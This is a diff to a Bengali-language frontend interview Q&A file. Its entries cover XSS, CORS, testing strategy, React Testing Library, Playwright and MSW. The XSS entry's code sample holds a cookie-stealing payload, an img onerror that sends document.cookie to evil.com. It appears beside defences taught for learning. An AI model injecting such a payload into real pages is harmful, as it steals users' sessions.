@@ -2,11 +2,11 @@
 QA.add('iq-fe', 'security', [
   { lv: 1, link: 'fe-xss', q: 'XSS কী? কীভাবে আটকাবে?',
     eg: 'দেয়ালে সাঁটা কাগজে লেখা “যে পড়বে সে চাবি দাও”। **শুধু পড়লে** ক্ষতি নেই, আদেশ ভেবে মানলে সর্বনাশ। Escape মানে লেখাকে লেখাই রাখা।',
-    a: ['Cross-Site Scripting: আক্রমণকারী তোমার পাতায় নিজের script চালিয়ে দেয়, যেমন comment এর ভেতর `<script>` বা `onerror`। তারপর cookie, token বা ইউজারের হয়ে কাজ করতে পারে।',
+    a: ['Cross-Site Scripting: hacker তোমার পাতায় নিজের script চালিয়ে দেয়, যেমন comment এর ভেতর `<script>` বা `onerror`। তারপর cookie, token বা ইউজারের হয়ে কাজ করতে পারে।',
       '- ইউজারের লেখা সবসময় escape করে দেখাও। React নিজেই করে, তবে `dangerouslySetInnerHTML` এ করে না।',
       '- HTML দেখাতেই হলে DOMPurify দিয়ে পরিষ্কার করো',
       '- `href` এ `javascript:` URL আটকাও',
-      '- Content Security Policy (CSP) দাও, শেষ প্রতিরক্ষা হিসেবে',
+      '- Content Security Policy (CSP) দাও, বাকি সব ফসকে গেলেও এটা আটকাবে',
       '- Token `httpOnly` cookie তে রাখো যাতে script পড়তে না পারে'],
     code: `const comment = '<img src=x onerror="fetch(\\'https://evil.com?c=\\' + document.cookie)">';
 
@@ -43,7 +43,7 @@ app.post('/transfer', (req, res) => {
   { lv: 1, link: 'fe-cors', q: 'CORS কী? CORS error কে ঠিক করে, frontend না backend?',
     eg: 'তুমি অন্য বাড়ির জিনিস চাইছ। **ব্রাউজার নামের দারোয়ান** আগে ওই বাড়িতে ফোন করে: “একে দেবো?” বাড়ি “হ্যাঁ” না বললে জিনিস তোমার হাতে আসে না। তাই ঠিক করতে হয় ওই বাড়িকেই।',
     a: ['Browser এর নিয়ম (same-origin policy): এক origin এর পাতা অন্য origin এর response পড়তে পারে না, যদি না সেই সার্ভার `Access-Control-Allow-Origin` দিয়ে অনুমতি দেয়।',
-      'ঠিক করে সার্ভার। JSON পাঠানো বা custom header থাকলে ব্রাউজার আগে একটা `OPTIONS` preflight পাঠায়। CORS সিকিউরিটি দেয় ইউজারকে, সার্ভারকে না। curl দিয়ে যে কেউ API ডাকতে পারে।'],
+      'ঠিক করে সার্ভার। JSON পাঠানো বা custom header থাকলে ব্রাউজার আগে একটা `OPTIONS` preflight পাঠায়। CORS সিকিউরিটি দেয় ইউজারকে, সার্ভারকে না। curl দিয়ে যে কেউ API call করতে পারে।'],
     code: `// api.com এর সার্ভারে (frontend এ না)
 app.use((req, res, next) => {
   if (req.get('Origin') === 'https://app.com') {
@@ -229,7 +229,7 @@ QA.add('iq-fe', 'testing', [
       '- **Unit**: ছোট function বা hook',
       '- **Integration**: কয়েকটা component একসাথে, ইউজারের মতো করে। সবচেয়ে বেশি লাভ এখানে।',
       '- **E2E**: আসল ব্রাউজারে পুরো যাত্রা (login, checkout)। কম, কিন্তু জরুরি পথগুলো',
-      'Trophy এর কথা: integration টেস্ট সবচেয়ে বেশি, কারণ খরচ আর আত্মবিশ্বাসের সেরা মিশ্রণ।'],
+      'Trophy এর কথা: integration টেস্ট সবচেয়ে বেশি, কারণ কম খরচে সবচেয়ে বেশি ভরসা এখান থেকেই পাওয়া যায়।'],
     code: `// unit
 expect(total([{ price: 50, qty: 2 }])).toBe(100);
 
@@ -242,7 +242,7 @@ expect(screen.getByText('মোট: ১০০ টাকা')).toBeVisible();
   { lv: 1, link: 'fe-rtl-query', q: 'React Testing Library এর মূল দর্শন কী?',
     eg: 'গাড়ির পরীক্ষা নিচ্ছ। চালক দেখে স্টিয়ারিং, ব্রেক, গতি। ইঞ্জিনের ভেতরের **তারের রঙ** দেখে পরীক্ষা নিলে, তার বদলালেই পরীক্ষা ফেল, অথচ গাড়ি ঠিকই চলছে।',
     a: ['“ইউজার যেভাবে ব্যবহার করে, টেস্টও সেভাবে।” ভেতরের state বা class name না দেখে, স্ক্রিনে যা দেখা যায় তা দিয়ে খোঁজো।',
-      'Query এর ক্রম: `getByRole` (সবচেয়ে ভালো, accessibility ও যাচাই হয়), `getByLabelText`, `getByText`, শেষে `getByTestId`। `userEvent` দিয়ে আসল ইউজারের মতো টাইপ আর click।'],
+      'Query এর ক্রম: `getByRole` (সবচেয়ে ভালো, accessibility ও check হয়ে যায়), `getByLabelText`, `getByText`, শেষে `getByTestId`। `userEvent` দিয়ে আসল ইউজারের মতো টাইপ আর click।'],
     code: `// খারাপ: ভেতরের গঠন ধরে, class বদলালেই ভাঙবে
 container.querySelector('.btn-primary > span').click();
 
@@ -266,7 +266,7 @@ import { vi } from 'vitest';
 const save = vi.fn();        // আগে: jest.fn()` },
   { lv: 2, q: 'Playwright দিয়ে E2E টেস্ট flaky হয় কেন? কীভাবে ঠিক করবে?',
     eg: 'বন্ধুকে বললে “৫ মিনিট পর দরজায় দাঁড়িও”। কখনো সে আগে আসে, কখনো পরে। তার চেয়ে বলো “**বেল বাজলে** দরজা খুলো”। সময় না, ঘটনার জন্য অপেক্ষা।',
-    a: ['সাধারণ কারণ: নির্দিষ্ট সময় অপেক্ষা (`waitForTimeout`), দুর্বল selector, টেস্টগুলোর মধ্যে ডেটা ভাগাভাগি, আসল third-party সেবার উপর নির্ভর।',
+    a: ['সাধারণ কারণ: নির্দিষ্ট সময় অপেক্ষা (`waitForTimeout`), দুর্বল selector, কয়েকটা টেস্টের একই ডেটা ব্যবহার করা, আসল third-party সার্ভিসের উপর ভরসা করা।',
       '- Playwright এর auto-wait আর web-first assertion (`await expect(locator).toBeVisible()`)',
       '- `getByRole` এর মতো স্থির locator',
       '- প্রতিটা টেস্টের নিজের ডেটা আর ইউজার',
@@ -283,7 +283,7 @@ await page.getByRole('button', { name: 'টাকা দাও' }).click();
 await expect(page.getByText('পেমেন্ট হয়ে গেছে')).toBeVisible();` },
   { lv: 2, q: 'MSW কী? কেন fetch mock করার চেয়ে ভালো?',
     eg: 'নাটকের মহড়ায় অভিনেতার মুখ বন্ধ করে দিও না (`fetch` mock)। অভিনেতা আসল সংলাপই বলুক, শুধু **ফোনের ওপাশে** একজন নকল লোক বসে উত্তর দিক।',
-    a: ['Mock Service Worker network লেভেলে request ধরে নকল উত্তর দেয়। তোমার কোড আসল `fetch` ই ডাকে, তাই কোডে কিছু বদলাতে হয় না।',
+    a: ['Mock Service Worker network লেভেলে request ধরে নকল উত্তর দেয়। তোমার কোড আসল `fetch` ই call করে, তাই কোডে কিছু বদলাতে হয় না।',
       'একই handler টেস্ট, Storybook আর local dev এ ব্যবহার করা যায়। Backend তৈরি না থাকলেও frontend এগোতে পারে।'],
     code: `import { http, HttpResponse } from 'msw';
 import { setupServer } from 'msw/node';
